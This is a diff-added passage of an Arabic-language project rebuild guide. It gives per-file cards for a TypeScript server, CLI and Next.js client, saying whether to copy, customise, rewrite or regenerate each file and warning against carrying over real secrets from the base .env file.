+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/routes/conversations.routes.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 36: server/src/http/routes/sessions.routes.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/routes/sessions.routes.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 37: server/src/http/controllers/auth.controller.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/controllers/auth.controller.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 38: server/src/http/controllers/conversation.controller.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/controllers/conversation.controller.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 39: server/src/http/controllers/session.controller.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/http/controllers/session.controller.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 40: server/src/repositories/conversation.repository.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/repositories/conversation.repository.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 41: server/src/repositories/session.repository.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/repositories/session.repository.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 42: server/src/services/conversation.service.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/services/conversation.service.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 43: server/src/services/chat.service.ts
+
+- القرار: **انسخ الهيكل وافهمه**.
+- لماذا: انسخ الملف من الأساسي. لا تغير أسماء الدوال المصدرة لأن ملفات أخرى تستوردها بنفس الأسماء.
+- من أي مرحلة: المرحلتان 4 و 5.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/services/chat.service.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 44: server/src/cli/main.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/main.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 45: server/src/cli/lib/user-config.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/lib/user-config.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 46: server/src/cli/lib/api-client.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/lib/api-client.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 47: server/src/cli/lib/date-formatter.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/lib/date-formatter.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 48: server/src/cli/ai/ai-service.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 49: server/src/cli/ai/model.factory.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 50: server/src/cli/chat/session-context.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 51: server/src/cli/chat/chat-session.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 52: server/src/cli/chat/chat-with-plan.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 53: server/src/cli/chat/chat-with-ai-agent.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 54: server/src/cli/chat/markdown.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/chat/markdown.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 55: server/src/cli/chat/types.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/chat/types.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 56: server/src/cli/tools/tool-registry.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 57: server/src/cli/tools/tool-selector.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 58: server/src/cli/commands/ai/setup.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/commands/ai/setup.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 59: server/src/cli/commands/ai/doctor.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/commands/ai/doctor.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 60: server/src/cli/commands/ai/history.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/commands/ai/history.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 61: server/src/cli/commands/ai/wakeUp.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/commands/ai/wakeUp.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 62: server/src/cli/commands/auth/login.ts
+
+- القرار: **انسخ ثم خصص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم خصص ما يخص مشروعك فقط.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `server/src/cli/commands/auth/login.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 63: server/src/config/agent.config.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 64: server/src/config/tool.config.ts
+
+- القرار: **لا تنشئ — الملف حُذف من الأساسي**.
+- لماذا: كان واجهة توافقية (façade) تعيد تصدير سجل الأدوات، ولم يعد أي ملف يستورده بعد توحيد الوصول عبر `cli/tools/tool-registry.ts`. لا تنشئ ملفاً بنفس الاسم في مشروعك.
+
+### بطاقة 65: server/src/config/local-tools.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 66: server/src/config/power-tools.ts
+
+- القرار: **افهم ثم اكتب بأسلوبك**.
+- لماذا: اقرأ الملف الأساسي وافهم الواجهات (أسماء الدوال والمدخلات والمخرجات) ثم اكتب نسختك بنفس الأسماء حتى يتوافق باقي الكود.
+- من أي مرحلة: المرحلتان 6 و 7.
+
+- ماذا تقرأ من الأساسي: أسماء الدوال المصدرة والمدخلات والمخرجات فقط.
+- ماذا تكتب بنفسك: جسم الدوال والتعليقات والنصوص بأسلوبك مع نفس الأسماء.
+
+### بطاقة 67: client/package.json
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 68: client/tsconfig.json
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 69: client/next.config.ts
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 70: client/postcss.config.mjs
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 71: client/.env.example
+
+- القرار: **ولد بالأمر ثم قارن**.
+- لماذا: لا تنسخ لصقا أعمى. أنشئ الملف بأمر التهيئة الخاص بأداته ثم انقل منه الخانات المهمة فقط الموجودة في الأساسي.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تولد بالأمر: الملف كاملا بأداته ثم تقارن مع الأساسي حقلا بحقل.
+- ماذا تنقل من الأساسي: الحقول المذكورة في شرح المرحلة 2 فقط.
+
+### بطاقة 72: client/app/layout.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/layout.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 73: client/app/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 74: client/app/globals.css
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/globals.css` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 75: client/app/(auth)/layout.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/(auth)/layout.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 76: client/app/(auth)/sign-in/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/(auth)/sign-in/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 77: client/app/approve/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/approve/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 78: client/app/device/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/device/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 79: client/app/dashboard/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/dashboard/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 80: client/app/dashboard/[id]/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/dashboard/[id]/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 81: client/app/profile/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/profile/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 82: client/app/settings/page.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/app/settings/page.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 83: client/lib/env.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/lib/env.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 84: client/lib/auth-client.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/lib/auth-client.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 85: client/lib/api.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/lib/api.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 86: client/lib/conversations.ts
+
+- القرار: **انسخ ثم بدل القيم فقط**.
+- لماذا: انسخ الهيكل كاملا من الملف الأساسي وغير فقط القيم الخاصة بك: الأسماء والروابط والمفاتيح.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/lib/conversations.ts` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 87: client/lib/utils.ts
+
+- القرار: **لا تنسخ — الملف حُذف من الأساسي**.
+- لماذا: كان غلافاً زائداً؛ المكوّنات تستورد `cn` مباشرة من حزمة `cn` على npm، فلم يعد الملف مستخدماً وأزيل لتفادي ملفين بنفس الاسم.
+
+### بطاقة 88: client/components/site-header.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/components/site-header.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 89: client/components/dashboard-shell.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/components/dashboard-shell.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### بطاقة 90: client/components/conversation-card.tsx
+
+- القرار: **انسخ ثم خصص النصوص**.
+- لماذا: ابدأ من نسخة الملف الأساسي ثم بدل النصوص والعناوين والألوان بما يناسب مشروعك. مكونات ui تولد بأمر shadcn ولا تنسخ يدويا.
+- من أي مرحلة: المرحلة 8.
+
+- ماذا تأخذ من الأساسي: كل محتوى الملف `client/components/conversation-card.tsx` من أول سطر إلى آخر سطر.
+- ماذا لا تأخذ: لا تأخذ أي قيمة سرية حقيقية من ملف `.env` الأساسي، خذ القالب من `.env.example` فقط.
+
+### ملحق الفصل 18: ملفات لا تلمسها أبدا من الأساسي
+
+- لا تنسخ `.env` ولا `node_modules` ولا `dist` ولا `.next` أبدا. انسخ الملفات فقط من بطاقات الفصل 18.
